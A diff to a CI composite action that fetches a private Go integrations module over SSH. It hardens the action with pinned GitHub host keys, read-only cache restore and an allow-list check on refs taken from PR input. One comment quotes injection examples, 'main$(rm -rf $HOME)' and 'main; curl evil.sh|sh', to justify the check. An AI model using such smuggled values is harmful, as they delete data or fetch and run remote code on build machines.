@@ -6,46 +6,125 @@ inputs:
     description: 'The private SSH deploy key for the integrations repository.'
     required: true
   go-cache:
-    description: 'Whether to enable Go module caching (default: true).'
+    description: 'Whether to restore the public Go cache read-only (default: true). Never saves caches from private-parser runs.'
     required: false
     default: 'true'
   integration-ref:
     description: 'The git ref (branch, tag, or commit) of the integrations repo.'
     required: true
+    # Default back to 'main' so downstream workflows that don't pass
+    # integration-ref explicitly stay pinned to a stable ref after
+    # this PR merges. Cross-repo CI during review (where we want the
+    # proxy-v2-foundation build to pick up feat/v2-native-parsers in
+    # the integrations repo) is wired via the repo-level
+    # `vars.INTEGRATION_REF` variable — see the
+    # `INTEGRATION_REF: ${{ vars.INTEGRATION_REF || 'main' }}` env
+    # lines at the top of prepare_and_run*.yml / golangci-lint.yml.
+    # Set that repo variable to feat/v2-native-parsers during the
+    # review window; unset it (or it falls back to 'main') after
+    # merge — no action.yaml changes needed.
     default: 'main'
 
 runs:
   using: composite
   steps:
     - name: Set up Go
-      uses: actions/setup-go@v5
+      id: go
+      uses: actions/setup-go@v6
       with:
-        go-version: ">=1.24"
-        cache: ${{ inputs.go-cache }}
+        go-version-file: go.mod
+        # SECURITY: never enable actions/setup-go's built-in cache in this
+        # composite action. setup-go's post-job hook saves BOTH GOMODCACHE
+        # and GOCACHE AFTER `go get github.com/keploy/integrations` and
+        # `go build`, which writes private source and compiled objects into
+        # refs/heads/main Actions caches that fork PRs can restore. When
+        # inputs.go-cache is true, restore the public setup-go cache
+        # read-only below (actions/cache/restore has no post-save hook).
+        cache: false
 
-    # --- Linux/macOS: Add Known Hosts ---
+    - name: Resolve public Go cache paths and key (non-Windows)
+      if: inputs.go-cache == 'true' && runner.os != 'Windows'
+      id: go-cache-unix
+      shell: bash
+      env:
+        RUNNER_OS_VAL: ${{ runner.os }}
+        RUNNER_ARCH_VAL: ${{ runner.arch }}
+        GO_VER: ${{ steps.go.outputs.go-version }}
+      run: |
+        arch="$(printf '%s' "$RUNNER_ARCH_VAL" | tr '[:upper:]' '[:lower:]')"
+        if [ "$RUNNER_OS_VAL" = "Linux" ] && [ -n "${ImageOS:-}" ]; then
+          prefix="setup-go-${RUNNER_OS_VAL}-${arch}-${ImageOS}-go-${GO_VER}-"
+        else
+          prefix="setup-go-${RUNNER_OS_VAL}-${arch}-go-${GO_VER}-"
+        fi
+        {
+          printf 'gomodcache=%s\n' "$(go env GOMODCACHE)"
+          printf 'gocache=%s\n' "$(go env GOCACHE)"
+          printf 'prefix=%s\n' "$prefix"
+        } >> "$GITHUB_OUTPUT"
+
+    - name: Resolve public Go cache paths and key (Windows)
+      if: inputs.go-cache == 'true' && runner.os == 'Windows'
+      id: go-cache-win
+      shell: pwsh
+      env:
+        RUNNER_OS_VAL: ${{ runner.os }}
+        RUNNER_ARCH_VAL: ${{ runner.arch }}
+        GO_VER: ${{ steps.go.outputs.go-version }}
+      run: |
+        $arch = $env:RUNNER_ARCH_VAL.ToLowerInvariant()
+        $prefix = "setup-go-$($env:RUNNER_OS_VAL)-$arch-go-$($env:GO_VER)-"
+        "gomodcache=$(go env GOMODCACHE)" | Out-File -FilePath $env:GITHUB_OUTPUT -Encoding utf8 -Append
+        "gocache=$(go env GOCACHE)" | Out-File -FilePath $env:GITHUB_OUTPUT -Encoding utf8 -Append
+        "prefix=$prefix" | Out-File -FilePath $env:GITHUB_OUTPUT -Encoding utf8 -Append
+
+    - name: Restore public Go cache (read-only)
+      if: inputs.go-cache == 'true'
+      uses: actions/cache/restore@v4
+      with:
+        path: |
+          ${{ runner.os == 'Windows' && steps.go-cache-win.outputs.gomodcache || steps.go-cache-unix.outputs.gomodcache }}
+          ${{ runner.os == 'Windows' && steps.go-cache-win.outputs.gocache || steps.go-cache-unix.outputs.gocache }}
+        key: ${{ runner.os == 'Windows' && steps.go-cache-win.outputs.prefix || steps.go-cache-unix.outputs.prefix }}${{ hashFiles('**/go.sum') }}
+        restore-keys: |
+          ${{ runner.os == 'Windows' && steps.go-cache-win.outputs.prefix || steps.go-cache-unix.outputs.prefix }}${{ hashFiles('go.sum') }}
+          ${{ runner.os == 'Windows' && steps.go-cache-win.outputs.prefix || steps.go-cache-unix.outputs.prefix }}
+
+    # --- Add Known Hosts (all OSes) ---
+    #
+    # GitHub's published SSH host keys, from .github/ssh/github_known_hosts
+    # (which cites their source), never `ssh-keyscan github.com`: a
+    # run-time scan fails the step when the runner's DNS or port 22 blips,
+    # and trusts whatever answers. github-host-keys.tests.sh (this step) and
+    # setup-git-isolation.tests.ps1 (the Windows one) check that each writes
+    # the pinned keys with no network call.
     - name: Add GitHub to known hosts (non-Windows)
       if: runner.os != 'Windows'
       shell: bash
       run: |
         mkdir -p ~/.ssh
-        ssh-keyscan github.com >> ~/.ssh/known_hosts
+        grep '^github\.com ' "$GITHUB_ACTION_PATH/../../ssh/github_known_hosts" >> ~/.ssh/known_hosts
 
-    # --- Windows: Add Known Hosts ---
+    # Skip when GIT_SSH_COMMAND is already set (per-run isolation handles known_hosts)
     - name: Add GitHub to known hosts (Windows)
-      if: runner.os == 'Windows'
+      if: runner.os == 'Windows' && !env.GIT_SSH_COMMAND
       shell: pwsh
       run: |
         $sshDir = Join-Path $Env:USERPROFILE ".ssh"
         if (-not (Test-Path -Path $sshDir)) {
             New-Item -ItemType Directory -Path $sshDir -Force | Out-Null
         }
-        # Using ascii ensures no BOM issues with SSH
-        ssh-keyscan github.com | Out-File -FilePath (Join-Path $sshDir "known_hosts") -Encoding ascii -Append
+        $knownHosts = Join-Path $sshDir "known_hosts"
+        # The pinned keys, as in the non-Windows step. Ascii encoding avoids
+        # BOM issues with OpenSSH's parser.
+        $pinned = Join-Path (Join-Path (Split-Path -Parent (Split-Path -Parent $Env:GITHUB_ACTION_PATH)) "ssh") "github_known_hosts"
+        $keys = @(Get-Content -LiteralPath $pinned | Where-Object { $_ -match '^github\.com ' })
+        if ($keys.Count -eq 0) { throw "No github.com host keys in $pinned." }
+        $keys | Out-File -FilePath $knownHosts -Encoding ascii -Append
 
     # --- SSH Agent (Common) ---
     - name: Load Private SSH Key
-      uses: webfactory/ssh-agent@v0.9.0
+      uses: webfactory/ssh-agent@v0.10.0
       with:
         ssh-private-key: ${{ inputs.ssh-private-key }}
 
@@ -55,12 +134,135 @@ runs:
       shell: bash
       env:
         INTEGRATION_REF: ${{ inputs.integration-ref }}
+        # head_ref is set on pull_request events (the PR branch name);
+        # empty on push events. We use it to auto-pair cross-repo
+        # feature branches that share a name between keploy and
+        # keploy/integrations.
+        GITHUB_HEAD_REF_VAL: ${{ github.head_ref }}
+        # PR body, used to discover an explicit `Integration-Ref:` tag
+        # for cross-repo PRs whose branch names don't match (the common
+        # case — keploy feature branches follow `feat/*` while
+        # integrations uses `<topic>-features` / etc.).
+        # Guard the pull_request.body access: this composite action
+        # runs from push and tag workflows too, where
+        # `github.event.pull_request` is null and the unguarded
+        # expression evaluates to an empty string with a noisy warning
+        # (or, on some runner versions, errors out). The short-circuit
+        # leaves PR_BODY empty for non-PR events; the bash/pwsh
+        # extractors below already treat empty as "no override".
+        PR_BODY: ${{ github.event_name == 'pull_request' && github.event.pull_request.body || '' }}
       run: |
         git config --global url."git@github.com:".insteadOf "https://github.com/"
-        
-        echo "Fetching private integrations dependency via SSH..."
-        GOPRIVATE=github.com/keploy/integrations go get github.com/keploy/integrations@${INTEGRATION_REF}
-        
+
+        # Bounded retry for the go commands below — both speculative fetches
+        # and the authoritative one. These are the most failure-prone network
+        # calls in CI: they reach github.com over SSH for every build and lint
+        # job, and github.com sheds SSH sessions under load with a rejection
+        # that reads as permanent (see go-retry.sh's GO_RETRY_RE). The
+        # authoritative fetch was the one `go get` in the repo with no retry at
+        # all, so a shed session failed the lane outright.
+        # shellcheck source=/dev/null
+        source "${GITHUB_WORKSPACE}/.github/workflows/test_workflow_scripts/go-retry.sh"
+        # integration_ref_of_body, shared with integrations-tests.sh.
+        # shellcheck source=/dev/null
+        source "${GITHUB_WORKSPACE}/.github/workflows/test_workflow_scripts/integration-ref.sh"
+
+        # Cross-repo integrations-ref resolution order (first hit wins):
+        #
+        #   1. `Integration-Ref: <branch-or-sha>` line in the PR body —
+        #      explicit opt-in for cross-repo CI pairing. Case-insensitive
+        #      label so `INTEGRATION-REF:` / `integration-ref:` also
+        #      match. Anything up to whitespace/newline is the ref.
+        #   2. PR head branch name (github.head_ref) — auto-paired when
+        #      both repos use the same branch name for a feature.
+        #   3. The configured `integration-ref` input (wired from
+        #      vars.INTEGRATION_REF || 'main' at the workflow level).
+        #
+        # Each step runs `go get`; the first one to succeed short-
+        # circuits. Failures in (1) and (2) are swallowed — the
+        # authoritative fetch is (3), which propagates any real error.
+        FETCHED=0
+        # safe_ref_re — accept only the character set legal for git
+        # branch names, tags, commits, and Go module versions. The ref
+        # is derived from untrusted input (PR body, branch name), and
+        # although `go get` itself rejects shell metacharacters in the
+        # URL fragment the surrounding bash command still treats
+        # `${ref}` as a string to be interpolated; a value like
+        # "main$(rm -rf $HOME)" or "main; curl evil.sh|sh" would
+        # expand under the workflow's default IFS handling. Reject
+        # anything outside the allow-list before we let the value
+        # reach `go get`. The `+` is included so `+incompatible` Go
+        # module pseudo-versions (e.g. `v3.5.3+incompatible`) pass.
+        safe_ref_re='^[A-Za-z0-9._/+-]+$'
+        try_fetch() {
+          local ref="$1"
+          local source="$2"
+          [ -z "$ref" ] && return 1
+          [ "$ref" = "$INTEGRATION_REF" ] && return 1  # skip duplicate fetch
+          if ! [[ "$ref" =~ $safe_ref_re ]]; then
+            echo "  ✗ rejecting ref \"$ref\" (from $source): contains characters outside [A-Za-z0-9._/+-]; use a valid branch, tag, commit, or Go module version"
+            return 1
+          fi
+          echo "Trying integrations@${ref} (from ${source})"
+          # Retried too, and for a sharper reason than the authoritative fetch
+          # below. A shed SSH session here is indistinguishable from "that
+          # branch does not exist", so it falls through and builds
+          # integrations@main — the WRONG ref, silently, on a PR that was
+          # deliberately paired with a cross-repo branch. go_retry only retries
+          # the transient patterns, so a ref that genuinely is not there still
+          # fails on the first attempt and costs nothing.
+          #
+          # stderr stays suppressed: a missing ref is the ordinary case and its
+          # error is noise. go_retry matches on its own captured copy, not on
+          # this stream, so the retry still works.
+          # A 1s backoff, not go_retry's default 5s: stderr is suppressed here,
+          # so a retry is invisible, and a speculative fetch should not stall
+          # the step for seconds with nothing in the log to explain it.
+          if GOPRIVATE=github.com/keploy/integrations GO_RETRY_MAX_ATTEMPTS=2 GO_RETRY_BACKOFF=1 GO_RETRY_DIRECT_FROM=99 \
+            go_retry get "github.com/keploy/integrations@${ref}" 2>/dev/null; then
+            echo "✓ Fetched integrations@${ref}"
+            FETCHED=1
+            return 0
+          fi
+          echo "  ✗ fetch failed for ${ref}; continuing"
+          return 1
+        }
+
+        # Step 1: PR body override. integration-ref.sh reads it: the
+        # first word after the first Integration-Ref line, any case, after
+        # an optional list or quote marker, with a CRLF body's CRs dropped.
+        BODY_REF="$(integration_ref_of_body "$PR_BODY")"
+        if [ -n "$BODY_REF" ] && [ "$FETCHED" != "1" ]; then
+          try_fetch "$BODY_REF" "PR body Integration-Ref" || true
+        fi
+
+        # Step 2: head-branch auto-pair.
+        if [ "$FETCHED" != "1" ]; then
+          try_fetch "$GITHUB_HEAD_REF_VAL" "github.head_ref" || true
+        fi
+
+        # Step 3: authoritative fall-through. Propagates errors.
+        # INTEGRATION_REF originates from `vars.INTEGRATION_REF` (a
+        # workflow-level config value) rather than untrusted PR input,
+        # but apply the same allow-list as the dynamic refs above so a
+        # mis-set repo variable can't drive arbitrary command
+        # execution either.
+        if [ "$FETCHED" != "1" ]; then
+          if ! [[ "$INTEGRATION_REF" =~ $safe_ref_re ]]; then
+            echo "::error::INTEGRATION_REF \"$INTEGRATION_REF\" contains characters outside [A-Za-z0-9._/+-]; refusing to fetch"
+            exit 1
+          fi
+          echo "Fetching private integrations dependency via SSH (INTEGRATION_REF=${INTEGRATION_REF})..."
+          # GO_RETRY_DIRECT_FROM=99 pins every attempt to the default GOPROXY.
+          # The module itself is GOPRIVATE and always comes from git, so the
+          # proxy schedule cannot help it — but attempts 3-4 would otherwise
+          # flip its TRANSITIVE dependencies to `direct`, which is strictly
+          # riskier (a renamed or retagged upstream fails permanently direct
+          # where the proxy still serves it).
+          GOPRIVATE=github.com/keploy/integrations GO_RETRY_DIRECT_FROM=99 \
+            go_retry get "github.com/keploy/integrations@${INTEGRATION_REF}"
+        fi
+
         echo "Creating extraparsers.go (platform-independent)..."
         mkdir -p pkg/agent/proxy
         cat <<'EOF' > pkg/agent/proxy/extraparsers.go
@@ -69,6 +271,9 @@ runs:
         import (
         	_ "github.com/keploy/integrations/pkg/parsers"
         	_ "github.com/keploy/integrations/pkg/postgres/v2/types"
+        	// v3 — deterministic Postgres record/replay; registers at
+        	// priority 110 so new recordings pick it up over v2.
+        	_ "github.com/keploy/integrations/pkg/postgres/v3"
         )
         EOF
 
@@ -78,25 +283,104 @@ runs:
       shell: pwsh
       env:
         INTEGRATION_REF: ${{ inputs.integration-ref }}
+        GITHUB_HEAD_REF_VAL: ${{ github.head_ref }}
+        # Guard the pull_request.body access: this composite action
+        # runs from push and tag workflows too, where
+        # `github.event.pull_request` is null and the unguarded
+        # expression evaluates to an empty string with a noisy warning
+        # (or, on some runner versions, errors out). The short-circuit
+        # leaves PR_BODY empty for non-PR events; the bash/pwsh
+        # extractors below already treat empty as "no override".
+        PR_BODY: ${{ github.event_name == 'pull_request' && github.event.pull_request.body || '' }}
       run: |
-        git config --global url."git@github.com:".insteadOf "https://github.com/"
+        # Use job-scoped config when isolation is active, otherwise fall back to --global
+        if ($env:GIT_CONFIG_GLOBAL) {
+          git config --file $env:GIT_CONFIG_GLOBAL url."git@github.com:".insteadOf "https://github.com/"
+        } else {
+          git config --global url."git@github.com:".insteadOf "https://github.com/"
+        }
+        # Go shells out to git for module fetches. Keep the rewrite in the
+        # current process environment too, so go's child git process cannot
+        # miss it if a self-hosted runner has stale global config state.
+        $env:GIT_CONFIG_COUNT = "1"
+        $env:GIT_CONFIG_KEY_0 = "url.git@github.com:.insteadOf"
+        $env:GIT_CONFIG_VALUE_0 = "https://github.com/"
 
-        Write-Host "Fetching private integrations dependency via SSH..."
         $env:GOPRIVATE = "github.com/keploy/integrations"
-        go get "github.com/keploy/integrations@${{ inputs.integration-ref }}"
+        $Fetched = $false
+        # Same allow-list as the bash step: refuse refs containing
+        # anything outside the git-branch / Go module version legal
+        # set so a malicious PR body can't smuggle pwsh metacharacters
+        # into the `go get` invocation. The `+` is included so
+        # `+incompatible` Go module pseudo-versions (e.g.
+        # `v3.5.3+incompatible`) pass on Windows just like on Linux.
+        $SafeRefRe = '^[A-Za-z0-9._/+-]+$'
+
+        # Bounded retry for every go command below. See go-retry.ps1, and
+        # go-retry.sh for why only certain failures are treated as transient.
+        . "$env:GITHUB_WORKSPACE/.github/workflows/test_workflow_scripts/go-retry.ps1"
+        # Get-IntegrationRefOfBody, integration-ref.sh's Windows twin.
+        . "$env:GITHUB_WORKSPACE/.github/workflows/test_workflow_scripts/integration-ref.ps1"
+
+        function Try-Fetch([string]$Ref, [string]$Source) {
+          if ([string]::IsNullOrWhiteSpace($Ref)) { return $false }
+          if ($Ref -eq $env:INTEGRATION_REF) { return $false }
+          if ($Ref -notmatch $SafeRefRe) {
+            Write-Host "  rejecting ref '$Ref' (from $Source): contains characters outside [A-Za-z0-9._/+-]; use a valid branch, tag, commit, or Go module version"
+            return $false
+          }
+          Write-Host "Trying integrations@$Ref (from $Source)"
+          # Retried for the same reason as the bash arm's try_fetch: a shed
+          # SSH session here is indistinguishable from "that branch does not
+          # exist", so it falls through and builds integrations@main — the
+          # WRONG ref, silently, on a PR deliberately paired with a cross-repo
+          # branch. -Quiet because a missing ref is the ordinary case and its
+          # error is noise; only the transient patterns retry, so a ref that
+          # genuinely is not there still costs one attempt.
+          if (Invoke-GoWithRetry -GoArgs @("get", "github.com/keploy/integrations@$Ref") -MaxAttempts 2 -BackoffSeconds 1 -What "integrations@$Ref" -Quiet) {
+            Write-Host "Fetched integrations@$Ref"
+            return $true
+          }
+          Write-Host "  fetch failed for $Ref; continuing"
+          return $false
+        }
+
+        # Resolution order: PR body Integration-Ref → head_ref → input.
+        # See the non-Windows step for the full rationale.
+        # Read as the non-Windows step reads it (integration-ref.ps1).
+        $BodyRef = Get-IntegrationRefOfBody $env:PR_BODY
+
+        if ($BodyRef) { $Fetched = Try-Fetch $BodyRef "PR body Integration-Ref" }
+        if (-not $Fetched) { $Fetched = Try-Fetch $env:GITHUB_HEAD_REF_VAL "github.head_ref" }
+
+        if (-not $Fetched) {
+          if ($env:INTEGRATION_REF -notmatch $SafeRefRe) {
+            Write-Host "::error::INTEGRATION_REF '$env:INTEGRATION_REF' contains characters outside [A-Za-z0-9._/+-]; refusing to fetch"
+            exit 1
+          }
+          Write-Host "Fetching private integrations dependency via SSH (INTEGRATION_REF=$env:INTEGRATION_REF)..."
+          # Assigned and checked, because this is the authoritative fetch and a
+          # failure has to fail the step. Named $authFetched rather than
+          # $fetched: PowerShell identifiers are case-insensitive, so the latter
+          # would be the $Fetched flag above.
+          $authFetched = Invoke-GoWithRetry -GoArgs @("get", "github.com/keploy/integrations@$env:INTEGRATION_REF") -MaxAttempts 4 -What "integrations@$env:INTEGRATION_REF"
+          if (-not $authFetched) { throw "go get failed for integrations@$env:INTEGRATION_REF" }
+        }
 
         Write-Host "Creating extraparsers.go..."
         New-Item -ItemType Directory -Path "pkg/agent/proxy" -Force | Out-Null
-        
+
         # FIX 1: Indentation of Here-String is now safe for YAML
         $content = @"
         package proxy
 
         import (
         	_ "github.com/keploy/integrations/pkg/parsers"
+        	_ "github.com/keploy/integrations/pkg/postgres/v2/types"
+        	_ "github.com/keploy/integrations/pkg/postgres/v3"
         )
         "@
-        
+
         $content | Set-Content -Path "pkg/agent/proxy/extraparsers.go" -Encoding UTF8
 
     # --- Tidy (Split to avoid WSL error) ---
@@ -105,7 +389,20 @@ runs:
       shell: bash
       run: |
         echo "Tidying up Go modules..."
-        go mod tidy
+        # Wrapped for the same reason as the fetch above, and go-retry.sh's own
+        # preamble insists on it: guarding one command and leaving its siblings
+        # bare guards nothing. This resolves the whole module graph — the
+        # private module over SSH, every transitive dependency through the
+        # proxy — so it is the second most likely network call in this action.
+        #
+        # GO_RETRY_DIRECT_FROM=99 pins every attempt to the default GOPROXY, as
+        # the fetch above does and as the pwsh arm does. Letting attempts 3-4
+        # flip a WHOLE graph to `direct` is the case check-deprecated-deps.sh
+        # pins the same flag for: one renamed or retagged upstream then fails
+        # permanently where the proxy would still have served it.
+        # shellcheck source=/dev/null
+        source "${GITHUB_WORKSPACE}/.github/workflows/test_workflow_scripts/go-retry.sh"
+        GO_RETRY_DIRECT_FROM=99 go_retry mod tidy
 
     # FIX 2: Explicitly use pwsh on Windows to avoid 'bash' invoking WSL
     - name: Add any missing Go modules (Windows)
@@ -113,4 +410,13 @@ runs:
       shell: pwsh
       run: |
         Write-Host "Tidying up Go modules..."
-        go mod tidy
+        # Each `run:` is its own shell, so the helper is dot-sourced again here.
+        # Same argument as the bash arm: this resolves the whole module graph
+        # over the network. prepare_and_run.yml's build-windows-amd64 is also
+        # the only caller anywhere that passes go-cache: false, so there it
+        # resolves the graph cold; release.yml's windows build caches like
+        # everyone else.
+        . "$env:GITHUB_WORKSPACE/.github/workflows/test_workflow_scripts/go-retry.ps1"
+        if (-not (Invoke-GoWithRetry -GoArgs @("mod", "tidy") -What "go mod tidy")) {
+          throw "go mod tidy failed"
+        }
